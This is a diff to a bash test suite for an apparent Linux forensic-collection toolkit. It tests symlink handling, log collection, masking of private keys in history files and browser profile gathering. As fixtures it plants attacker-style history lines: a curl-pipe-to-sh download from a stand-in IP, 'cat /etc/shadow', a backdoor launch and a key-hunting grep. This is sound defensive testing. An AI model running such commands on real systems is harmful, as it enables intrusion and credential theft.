@@ -86,6 +86,32 @@ if [[ ${EUID} -eq 0 ]]; then
     : > "${LDIR_MODULE_LOG}"
     safe_copy "${TD}/nulllink.conf" "${WORK}/s2/"
     check "a link to /dev/null is a WARN (what is written there is discarded)" grep -q '^\[WARN\].*nulllink.conf.*/dev/null' "${LDIR_MODULE_LOG}"
+    check "the record names the file that was actually read" grep -qF "link.conf -> target.conf: copied the target's content (${TD}/target.conf)" "${WORK}/s2/_symlinks.txt"
+    # リンクの連鎖（v0.4.1 の検証の指摘 2）: root が置いたリンクの先が、root 以外の書ける場所にある
+    # リンクなら、そこから先は root 以外が決められる。途中のどのリンクも root しか変えられない場所に
+    # あるときだけたどる
+    mkdir -p "${TD}/userdir"; chown 4321:4321 "${TD}/userdir"
+    echo "canary-chained" > "${TD}/secret.conf"; chmod 600 "${TD}/secret.conf"
+    ln -s "${TD}/secret.conf" "${TD}/userdir/hop.conf"; chown -h 4321:4321 "${TD}/userdir/hop.conf"
+    ln -s "${TD}/userdir/hop.conf" "${TD}/chain.conf"
+    safe_copy "${TD}/chain.conf" "${WORK}/s3/"
+    check_not "link chain: a second hop that a user can change is not followed" grep -rq canary-chained "${WORK}/s3"
+    check "link chain: ... it is recorded as not followed, with the location that is not root-only" \
+        bash -c "grep -F 'chain.conf -> ' '${WORK}/s3/_symlinks.txt' | grep -q 'not followed (${TD}/userdir '"
+    ln -s "${TD}" "${TD}/userdir/d"; chown -h 4321:4321 "${TD}/userdir/d"
+    ln -s "${TD}/userdir/d/secret.conf" "${TD}/viadir.conf"
+    safe_copy "${TD}/viadir.conf" "${WORK}/s3/"
+    check_not "link chain: a directory link that a user can change, in the middle of the path, is not followed" grep -rq canary-chained "${WORK}/s3"
+    echo "user-kept file" > "${TD}/userdir/plain.conf"; chown 4321:4321 "${TD}/userdir/plain.conf"
+    ln -s "${TD}/userdir/plain.conf" "${TD}/plainlink.conf"
+    safe_copy "${TD}/plainlink.conf" "${WORK}/s3/"
+    check "link chain: a regular file in a service's directory is still copied (/etc/resolv.conf)" grep -qx "user-kept file" "${WORK}/s3/plainlink.conf"
+    ln -s chain2.conf "${TD}/chain1.conf"; ln -s target.conf "${TD}/chain2.conf"
+    safe_copy "${TD}/chain1.conf" "${WORK}/s3/"
+    check "link chain: a chain that stays in root-only locations is followed" grep -qx "real content" "${WORK}/s3/chain1.conf"
+    ln -s loopb.conf "${TD}/loopa.conf"; ln -s loopa.conf "${TD}/loopb.conf"
+    rc=0; timeout 20 bash -c "source '${TOOLKIT}/lib/common.sh'; safe_copy '${TD}/loopa.conf' '${WORK}/s3/'" || rc=$?
+    check "link chain: a loop does not hang (exit ${rc})" test "${rc}" -ne 124
 else
     echo "  skip - following links in root-only locations (needs root)"
 fi
@@ -296,6 +322,32 @@ check "newest file over the cap: status newest_over_cap, not capped (finding 5)"
 check "... the WARN says that nothing of the group was collected" grep -q '^\[WARN\].*\[web_apache\].*newest file.*nothing' "${LDIR_MODULE_LOG}"
 check_not "a directory link in a location others can write is not followed" test -e "${LDST}/mysql/x.log"
 check "... it is listed as a symlink that was not followed" grep -q $'^db_mysql\tsymlink_not_followed\t.*mysql -> ' "${LDST}/log_inventory.tsv"
+check "... and it is a WARN that names where the logs are (v0.4.1 finding 3)" \
+    grep -q "^\[WARN\].*\[db_mysql\].*${LG}/mysql .*${WORK}/outside_logs.*NOT collected" "${LDIR_MODULE_LOG}"
+check_not "a link to a file inside a log directory is not a WARN (only the listing)" grep -q '^\[WARN\].*error\.log' "${LDIR_MODULE_LOG}"
+if [[ ${EUID} -eq 0 ]]; then
+    # Ubuntu の形: /var/log は root:syslog 775。root が置いたリンク（/var/log/mysql -> /data/log/mysql）は、
+    # 行き先がサービスの持ち物でもたどる。グループの者が置いたリンクはたどらない
+    VL="${TD}/varlog"; mkdir -p "${VL}" "${TD}/data/mysql" "${TD}/data/redis"
+    chown 0:4321 "${VL}"; chmod 775 "${VL}"
+    echo "moved mysql log" > "${TD}/data/mysql/error.log"; chown -R 4321:4321 "${TD}/data/mysql"; chmod 750 "${TD}/data/mysql"
+    echo "canary-grouplink" > "${TD}/data/redis/redis.log"
+    ln -s "${TD}/data/mysql" "${VL}/mysql"
+    ln -s "${TD}/data/redis" "${VL}/redis"; chown -h 4321:4321 "${VL}/redis"
+    ML="${WORK}/moved.log"; : > "${ML}"
+    (
+        LDIR_LOG_SINCE_EPOCH=0 LDIR_LOG_MAX_MB=0 LDIR_MODULE_LOG="${ML}"
+        collect_log_group db_mysql "${VL}" "${WORK}/logs_moved" "${WORK}/logs_moved" 'mysql'
+        collect_log_group db_redis "${VL}" "${WORK}/logs_moved" "${WORK}/logs_moved" 'redis'
+    )
+    check "moved log directory: a root-owned link in a group-writable /var/log is followed" grep -qx "moved mysql log" "${WORK}/logs_moved/mysql/error.log"
+    check "moved log directory: ... the group is collected" grep -qE '^db_mysql +collected ' "${WORK}/logs_moved/log_summary.txt"
+    check_not "moved log directory: a link owned by a member of the group is not followed" grep -rq canary-grouplink "${WORK}/logs_moved"
+    check "moved log directory: ... and that is a WARN" grep -q '^\[WARN\].*\[db_redis\].*redis .*NOT collected' "${ML}"
+    check_not "moved log directory: the followed link is not a WARN" grep -q '^\[WARN\].*\[db_mysql\]' "${ML}"
+else
+    echo "  skip - log directories moved behind a link (needs root)"
+fi
 INV="${LDST}/log_inventory.tsv"; SUM="${LDST}/log_summary.txt"
 check "newest file is collected" test -f "${LDST}/nginx/access.log"
 check "rotated file within the cap is collected" test -f "${LDST}/nginx/access.log.1"
@@ -597,7 +649,20 @@ ln -s "${TR}/outside/x.fifo" "${B}/.python_history"
 ln -s /dev/zero "${B}/.lesshst"
 mkfifo "${B}/.mysql_history"
 echo "echo ldir-ok-history" > "${B}/.ash_history"
-printf -- '-----BEGIN PGP PRIVATE KEY BLOCK-----\ncanary-pgp\n-----END PGP PRIVATE KEY BLOCK-----\n' > "${B}/.sqlite_history"
+# 鍵の本体は実物と同じ形（64 文字の base64 の行）にする。目印だけの行と区別するため
+A51="AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+printf -- '.open x.db\n-----BEGIN PGP PRIVATE KEY BLOCK-----\nVersion: GnuPG v2\n\ncanarypgpAAAA%s\ncanarypgpend\n=AbCd\n-----END PGP PRIVATE KEY BLOCK-----\nselect 1;\n' "${A51}" > "${B}/.sqlite_history"
+# v0.4.1 の検証の指摘 1: 鍵の目印の文字列があるだけの履歴・初期化ファイル（鍵を探す grep を打った
+# 攻撃者の履歴がこの形）は、そのまま取る。鍵の本体が入っているものは、本体だけを伏せて残りを取る
+printf '%s\n' 'grep -rl -- "-----BEGIN RSA PRIVATE KEY-----" /home /etc 2>/dev/null' 'id' 'cat /etc/shadow' > "${B}/.psql_history"
+printf '%s\n' 'echo "-----BEGIN OPENSSH PRIVATE KEY-----" > /dev/null' 'nohup /tmp/.x/backdoor &' > "${B}/.zshrc"
+printf 'SET k "-----BEGIN RSA PRIVATE KEY-----\ncanaryrsaoneAA%s\ncanaryrsatwoAA%s\ncanaryrsaend==\n-----END RSA PRIVATE KEY-----"\nKEYS *\n' "${A51}" "${A51}" > "${B}/.rediscli_history"
+printf 'key = "-----BEGIN PRIVATE KEY-----\\ncanaryinlineA%s\\n-----END PRIVATE KEY-----\\n"\nputs 1\n' "${A51}" > "${B}/.irb_history"
+printf -- '-----BEGIN RSA PRIVATE KEY-----\ncanaryfakeAAAA%s\ncurl http://198.51.100.7/x.sh | sh\nwhoami\n' "${A51}" > "${B}/.Rhistory"
+printf 'PuTTY-User-Key-File-2: ssh-rsa\nEncryption: none\nComment: k\nPublic-Lines: 1\nputtypublicAAA%s\nPrivate-Lines: 2\ncanaryputtyAA%s\ncanaryputtyend\nPrivate-MAC: 0123abcd\n' "${A51}" "${A51}" > "${B}/.dbshell"
+printf 'bin\000ary -----BEGIN RSA PRIVATE KEY-----\ncanarybinary\n' > "${B}/.mongo_dbshell"
+mkdir -p "${B}/.config/app"
+printf '{"private_key": "-----BEGIN PRIVATE KEY-----\\ncanarytreeAAAA%s\\n-----END PRIVATE KEY-----\\n", "client_email": "svc@example.invalid"}\n' "${A51}" > "${B}/.config/app/creds.json"
 head -c 2097152 /dev/zero | tr '\0' x > "${B}/.node_repl_history"
 ln -s "${TR}/outside/root_only.txt" "${B}/.bashrc"
 echo "export LDIR_OK=1" > "${B}/.profile"
@@ -607,7 +672,13 @@ mkfifo "${B}/.config/autostart/pipe.desktop"
 ln -s "${TR}/outside/root_only.txt" "${B}/.VirtualBox/VirtualBox.xml"
 ln -s "${TR}/outside" "${TR}/home/carol/.config"
 ln -s "${TR}/outside" "${TR}/home/carol/.ssh"
-TRAP_HOMES="bob${TAB}${B}${TAB}passwd${NL}carol${TAB}${TR}/home/carol${TAB}passwd"
+# ユーザーごとの VirtualBox.xml（v0.4.1 の検証の指摘 5）と、複数のモジュールが見るリンク（指摘 8）
+mkdir -p "${TR}/home/dan/.config/VirtualBox" "${TR}/home/eve"
+printf '%s\n' '<VirtualBox>' '<Machine password="canaryvboxattr"/>' \
+    '<ExtraDataItem name="VBoxInternal/Devices/vnc/Password" value="canaryvboxextra"/>' \
+    '<MachineEntry uuid="{1}" src="/home/dan/vm/vm.vbox"/>' '</VirtualBox>' > "${TR}/home/dan/.config/VirtualBox/VirtualBox.xml"
+ln -s /dev/null "${TR}/home/eve/.config"
+TRAP_HOMES="bob${TAB}${B}${TAB}passwd${NL}carol${TAB}${TR}/home/carol${TAB}passwd${NL}dan${TAB}${TR}/home/dan${TAB}passwd${NL}eve${TAB}${TR}/home/eve${TAB}passwd"
 # run_mod <モジュール> <出力> [環境変数...]: 時間（60 秒）とファイルサイズ（40 MB）の上限付きで実行
 run_mod() {
     local mod="$1" out="$2"; shift 2
@@ -625,10 +696,38 @@ for mod in 15_execution.sh 35_virtualization.sh 40_auth.sh 50_persistence.sh; do
 done
 rc=0; run_mod 90_custom_environment.sh "${TO}" LDIR_USER_HOMES="${TRAP_HOMES}" LDIR_MODE=full || rc=$?
 check "traps: 90_custom_environment.sh (full mode) finishes and exits 0 (got ${rc})" test "${rc}" -eq 0
-check_not "traps: no private key content anywhere in the output" grep -rlE -- 'PRIVATE KEY( BLOCK)?-----' "${TO}"
+check_not "traps: no private key material anywhere in the output (no key line after a BEGIN line)" \
+    bash -c "grep -rhE -A3 -- '-----BEGIN [A-Z0-9 ]*PRIVATE KEY' '${TO}' | grep -qE '^[A-Za-z0-9+/=]{40,}\$'"
+check_not "traps: none of the planted key bodies is in the output" grep -rqE 'canary(pgp|rsa|inline|putty|tree|binary)' "${TO}"
 check_not "traps: the target of a link to a key is nowhere in the output" grep -rqF canary-userkey "${TO}"
 check_not "traps: files reached through links are nowhere in the output" grep -rqF canary-rootonly "${TO}"
-check_not "traps: a PGP private key block in a history file is not copied" grep -rqF canary-pgp "${TO}"
+UH="${TO}/execution/user_history/bob"
+check "key marker only: a history file that merely mentions the marker is copied unchanged (v0.4.1 finding 1)" \
+    test "$(sha256sum < "${B}/.psql_history")" = "$(sha256sum < "${UH}/.psql_history" 2>/dev/null)"
+check "key marker only: a shell init file that mentions the marker is copied unchanged" \
+    test "$(sha256sum < "${B}/.zshrc")" = "$(sha256sum < "${TO}/persistence/shell_init/bob/.zshrc" 2>/dev/null)"
+check_not "key marker only: ... and that is neither a WARN nor an exclusion" \
+    grep -qE '\.psql_history|\.zshrc' "${TO}/15_execution.log" "${TO}/50_persistence.log" "${TO}/execution/excluded_files.txt" "${TO}/persistence/excluded_files.txt"
+check "key in a history file: the commands around it are kept" grep -qx 'KEYS \*' "${UH}/.rediscli_history"
+check "key in a history file: the key lines are replaced by a marker" grep -q '^<redacted: 3 line(s) of private key material>$' "${UH}/.rediscli_history"
+check "key in a history file: it is recorded as key_masked" grep -q $'^key_masked\t.*\.rediscli_history' "${TO}/execution/excluded_files.txt"
+check "key in a history file: ... and is a WARN" grep -q '^\[WARN\].*\.rediscli_history.*private key material' "${TO}/15_execution.log"
+check "key in a history file: mtime is the original's" test "$(stat -c %Y "${UH}/.rediscli_history" 2>/dev/null)" = "$(stat -c %Y "${B}/.rediscli_history")"
+check "key on one line (\\n written out): masked, the next command is kept" bash -c "grep -q 'BEGIN PRIVATE KEY-----<redacted:' '${UH}/.irb_history' && grep -qx 'puts 1' '${UH}/.irb_history'"
+check "a made-up key block hides at most its own lines: the command after it is kept" grep -qx 'curl http://198.51.100.7/x.sh | sh' "${UH}/.Rhistory"
+check "PGP block: headers and the END line stay, the body is masked" bash -c "grep -qx 'select 1;' '${UH}/.sqlite_history' && grep -q '^<redacted: 2 line' '${UH}/.sqlite_history'"
+check "PuTTY key: the private lines are masked, the public lines are kept" bash -c "grep -q '^puttypublic' '${UH}/.dbshell' && grep -q '^<redacted: 2 line' '${UH}/.dbshell'"
+check_not "binary file with a key marker: not copied" test -e "${UH}/.mongo_dbshell"
+check "binary file with a key marker: recorded as secret, with the reason" grep -q $'^secret\t.*\.mongo_dbshell\t.*binary' "${TO}/execution/excluded_files.txt"
+check "directory copy (full mode): a key inside a JSON file is masked, the rest is kept" \
+    grep -q '"client_email": "svc@example.invalid"' "${TO}/custom_environment/custom_configs/user_config_bob/app/creds.json"
+VBX="$(find "${TO}/virtualization" -path '*user_dan/VirtualBox.xml' 2>/dev/null | head -1)"
+check "VirtualBox.xml of a user is copied (v0.4.1 finding 5)" grep -q 'src="/home/dan/vm/vm.vbox"' "${VBX:-/nonexistent}"
+check_not "VirtualBox.xml of a user: password values are masked" grep -rq canaryvbox "${TO}/virtualization"
+n_dup="$(cat "${TO}"/*.log | grep -c '^\[WARN\].*eve/\.config ')"
+check "a link seen by several modules is a WARN once, not once per module (got ${n_dup})" test "${n_dup}" -eq 1
+check "... every module still records it in its own excluded_files.txt" \
+    bash -c "test \"\$(grep -lF 'eve/.config -> /dev/null' '${TO}'/*/excluded_files.txt | wc -l)\" -eq 4"
 # ホームから写したものの置き場だけを見る（lsof_all.txt 等、ホストの状態の出力は実機では 1 MB を超える）
 big="$(find "${TO}/execution/user_history" "${TO}/config/user_ssh" "${TO}/persistence/shell_init" \
     -type f -size +1024k 2>/dev/null | head -3)"
@@ -649,7 +748,6 @@ check "traps: a link to /dev/null is recorded" grep -qF '.zsh_history -> /dev/nu
 check "traps: ... and is a WARN (history is being discarded)" grep -q '^\[WARN\].*\.zsh_history.*/dev/null' "${TO}/15_execution.log"
 check "traps: a file over the size cap is recorded" grep -q $'^over_size_cap\t.*\.node_repl_history' "${EX}"
 check "traps: ... and is a WARN" grep -q '^\[WARN\].*\.node_repl_history' "${TO}/15_execution.log"
-check "traps: a private key in a history file is recorded, not copied" grep -q $'^secret\t.*\.sqlite_history' "${EX}"
 check "traps: SSH: the known_hosts link is recorded" grep -qF '.ssh/known_hosts -> ' "${TO}/config/excluded_files.txt"
 check "traps: SSH: a linked ~/.ssh is recorded and not entered" grep -qF "carol/.ssh -> ${TR}/outside" "${TO}/config/excluded_files.txt"
 check "traps: autostart: a link inside the directory is recorded" grep -qF 'evil.desktop -> ' "${TO}/persistence/excluded_files.txt"
@@ -680,6 +778,74 @@ rc=0; run_mod 15_execution.sh "${TOS}" LDIR_USER_HOMES="$(ldir_compute_user_home
 me="$(id -un 2>/dev/null || echo "uid$(id -u)")"
 check_not "the history in a shared home is not named after the first account" test -e "${TOS}/execution/bash_history_svc-a"
 check "it is named after the owner of the file and the home" bash -c "ls '${TOS}/execution/' | grep -q '^bash_history_${me}@'"
+
+echo "== private key material is masked, a mere mention is not (v0.4.1 finding 1) =="
+km() { printf '%b' "$1" | ldir_mask_private_keys 2>/dev/null; }
+kn() { printf '%b' "$1" | { ldir_mask_private_keys > /dev/null; } 2>&1; }
+L64="MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQC7VJTUt9Us8cKj"
+check "a line that only mentions the marker is unchanged" \
+    test "$(km 'grep -r "-----BEGIN RSA PRIVATE KEY-----" /etc\nls\nid\n')" = "$(printf 'grep -r "-----BEGIN RSA PRIVATE KEY-----" /etc\nls\nid\n')"
+check "... and nothing is counted as masked" test "$(kn 'grep -r "-----BEGIN RSA PRIVATE KEY-----" /etc\nls\n')" = 0
+check "BEGIN and END on one grep line (a pattern, not a key) is unchanged" \
+    test "$(km 'grep -E "-----BEGIN RSA PRIVATE KEY-----|-----END RSA PRIVATE KEY-----" f\n')" = 'grep -E "-----BEGIN RSA PRIVATE KEY-----|-----END RSA PRIVATE KEY-----" f'
+check "a PEM key: no body line is left, the BEGIN and END lines stay" \
+    test "$(km "-----BEGIN PRIVATE KEY-----\n${L64}\n${L64}\nAbCd==\n-----END PRIVATE KEY-----\n" | grep -c -e MIIE -e AbCd -e 'PRIVATE KEY-----$')" -eq 2
+check "a PEM key: the count is the number of masked lines" test "$(kn "-----BEGIN PRIVATE KEY-----\n${L64}\n${L64}\nAbCd==\n-----END PRIVATE KEY-----\n")" = 3
+check "an encrypted PEM key: the headers pass, the body is masked" \
+    test "$(km "-----BEGIN RSA PRIVATE KEY-----\nProc-Type: 4,ENCRYPTED\nDEK-Info: AES-128-CBC,00\n\n${L64}\n-----END RSA PRIVATE KEY-----\n" | grep -c -e Proc-Type -e '^<redacted: 1 line')" -eq 2
+check "CRLF line endings and indentation (YAML) are handled" \
+    test "$(kn "key: |\n  -----BEGIN EC PRIVATE KEY-----\r\n  ${L64}\r\n  AbCd\r\n  -----END EC PRIVATE KEY-----\r\nnext: 1\n")" = 2
+check "a key body that starts on the BEGIN line is masked" \
+    test "$(kn "-----BEGIN PRIVATE KEY-----${L64}\n${L64}\n-----END PRIVATE KEY-----\n")" = 2
+check "a file without a trailing newline keeps its last line" test "$(km 'a\n-----BEGIN RSA PRIVATE KEY-----" x\nlast')" = "$(printf 'a\n-----BEGIN RSA PRIVATE KEY-----" x\nlast')"
+
+echo "== names with a newline are stored with %0A (v0.4.1 finding 6) =="
+NN="${WORK}/names"; mkdir -p "${NN}/logs/nginx" "${NN}/cfg/odd${NL}dir" "${NN}/metadata"
+echo one > "${NN}/logs/nginx/evil${NL}name.log"
+echo two > "${NN}/cfg/odd${NL}dir/inner${NL}file"
+echo three > "${NN}/logs/nginx/plain.log"
+ldir_normalize_names "${NN}" "${NN}/metadata/renamed_files.txt"
+check_not "no name with a newline is left" bash -c "find '${NN}' -name '*${NL}*' | grep -q ."
+check "the file is stored under the %0A name" grep -qx one "${NN}/logs/nginx/evil%0Aname.log"
+check "directories are renamed too" grep -qx two "${NN}/cfg/odd%0Adir/inner%0Afile"
+check "the renames are recorded (new name, original name with \\n)" grep -q $'^logs/nginx/evil%0Aname.log\tlogs/nginx/evil\\\\nname.log$' "${NN}/metadata/renamed_files.txt"
+check "a hash list of the result verifies (BusyBox sha256sum cannot write a name with a newline)" \
+    bash -c "cd '${NN}' && find . -type f ! -name hashes.txt -print0 | sort -z | xargs -0 sha256sum > hashes.txt && sha256sum -c hashes.txt"
+mkdir -p "${WORK}/names_none"; echo x > "${WORK}/names_none/a"
+ldir_normalize_names "${WORK}/names_none" "${WORK}/names_none/renamed_files.txt"
+check_not "nothing to rename: no record file is written" test -e "${WORK}/names_none/renamed_files.txt"
+
+echo "== a failed copy says when the output device is short of space (v0.4.1 finding 7) =="
+check "more bytes than the device has free: the note says so" \
+    test "$(_ldir_space_note "${WORK}" 1152921504606846976 | grep -c 'free on the output device')" -eq 1
+check "a file that fits: no note" test -z "$(_ldir_space_note "${WORK}" 1)"
+
+echo "== 80_web: snap and Flatpak browser profiles (v0.4.1 finding 4) =="
+WH="${WORK}/webhome/erin"
+for d in .mozilla/firefox/abcd1234.default-release .mozilla/firefox/efgh5678.work "snap/firefox/common/.mozilla/firefox/snap1234.default" \
+         ".var/app/org.mozilla.firefox/.mozilla/firefox/flat1234.default-release" "snap/chromium/common/chromium/Default" \
+         ".var/app/com.google.Chrome/config/google-chrome/Default" ".config/google-chrome/Profile 1"; do
+    mkdir -p "${WH}/${d}"
+done
+mkdir -p "${WH}/.mozilla/firefox/Crash Reports"
+for f in .mozilla/firefox/abcd1234.default-release .mozilla/firefox/efgh5678.work snap/firefox/common/.mozilla/firefox/snap1234.default \
+         .var/app/org.mozilla.firefox/.mozilla/firefox/flat1234.default-release; do
+    echo "places of ${f}" > "${WH}/${f}/places.sqlite"
+done
+echo "snap chromium history" > "${WH}/snap/chromium/common/chromium/Default/History"
+echo "flatpak chrome history" > "${WH}/.var/app/com.google.Chrome/config/google-chrome/Default/History"
+echo "chrome profile 1" > "${WH}/.config/google-chrome/Profile 1/History"
+WO="${WORK}/web_out"
+rc=0; run_mod 80_web.sh "${WO}" LDIR_USER_HOMES="erin${TAB}${WH}${TAB}passwd" LDIR_ENABLE_WEB=1 LDIR_MODE=full || rc=$?
+check "80_web exits 0 (got ${rc})" test "${rc}" -eq 0
+check "Firefox: the classic profile is collected" test -f "${WO}/web/firefox_erin_abcd1234.default-release/places.sqlite"
+check "Firefox: a profile with another name is collected" test -f "${WO}/web/firefox_erin_efgh5678.work/places.sqlite"
+check "Firefox (snap): the profile is collected" grep -q snap1234 "${WO}/web/firefox-snap_erin_snap1234.default/places.sqlite"
+check "Firefox (Flatpak): the profile is collected" test -f "${WO}/web/firefox-flatpak_erin_flat1234.default-release/places.sqlite"
+check "Chromium (snap): the profile is collected" grep -q "snap chromium" "${WO}/web/chromium-snap_erin_Default/History"
+check "Chrome (Flatpak): the profile is collected" grep -q "flatpak chrome" "${WO}/web/chrome-flatpak_erin_Default/History"
+check "Chrome: a numbered profile is still collected" test -f "${WO}/web/chrome_erin_Profile 1/History"
+check_not "Firefox: a directory that is not a profile is not listed" bash -c "ls '${WO}/web' | grep -q Crash"
 
 echo "== 60_logs: journal text keeps the newest entries; groups per product (findings 3, 5, 9) =="
 # systemd 252 の挙動を真似る journalctl: --since と -n を併せると、古い側の n 件を出す。
@@ -724,6 +890,20 @@ check_not "journal: the note does not point to logs/journal/ when no binary jour
 check "web: nginx is collected although apache's newest file is over the cap (finding 5)" test -f "${JO}/logs/nginx/access.log"
 check "web: apache and nginx are separate groups" grep -qE '^web_apache +newest_over_cap ' "${JO}/logs/log_summary.txt"
 check "packages: dnf5.log (Fedora 41 and later) is collected (finding 9)" test -f "${JO}/logs/dnf5.log"
+check "journal: the note names the option that set the limit" grep -q '^# PARTIAL RESULT: reached the limit of 5000 entries (--log-max-mb 1)' "${JP}"
+# 件数を環境変数で決めたとき・バイナリの journal が上限を超えたときの文言（v0.4.1 の検証の指摘 8）
+mkdir -p "${LR}/var/log/journal/0123"
+head -c 2097152 /dev/zero > "${LR}/var/log/journal/0123/system.journal"
+JO2="${WORK}/journal_out2"; mkdir -p "${JO2}/metadata"
+rc=0
+env -i PATH="${JMOCK}:${MINBIN}" LDIR_LOG_ROOT="${LR}" LDIR_MODE=fast LDIR_LOG_MAX_MB=100 LDIR_JOURNAL_MAX_MB=1 LDIR_JOURNAL_TEXT_MAX_LINES=50 \
+    LDIR_MODULE_LOG="${JO2}/module.log" timeout 120 "${MINBIN}/bash" "${TOOLKIT}/modules/60_logs.sh" "${JO2}" > "${JO2}/stdout.txt" 2>&1 || rc=$?
+check "60_logs (entry limit from the environment): exits 0 (got ${rc})" test "${rc}" -eq 0
+check "journal: a limit set by LDIR_JOURNAL_TEXT_MAX_LINES is named as such" \
+    grep -q '^# PARTIAL RESULT: reached the limit of 50 entries (LDIR_JOURNAL_TEXT_MAX_LINES)' "${JO2}/logs/journal_period.txt"
+check_not "journal: ... and --log-max-mb is not blamed for it" grep -q -e '--log-max-mb' "${JO2}/logs/journal_period.txt"
+check "binary journal over its cap: the WARN names --journal-max-mb" grep -q '^\[WARN\].*\[journal\].*--journal-max-mb' "${JO2}/module.log"
+check_not "binary journal over its cap: the WARN does not name --log-max-mb" grep -q '^\[WARN\].*\[journal\].*--log-max-mb' "${JO2}/module.log"
 
 echo "== command line =="
 COLLECT="${TOOLKIT}/ldir-collect.sh"
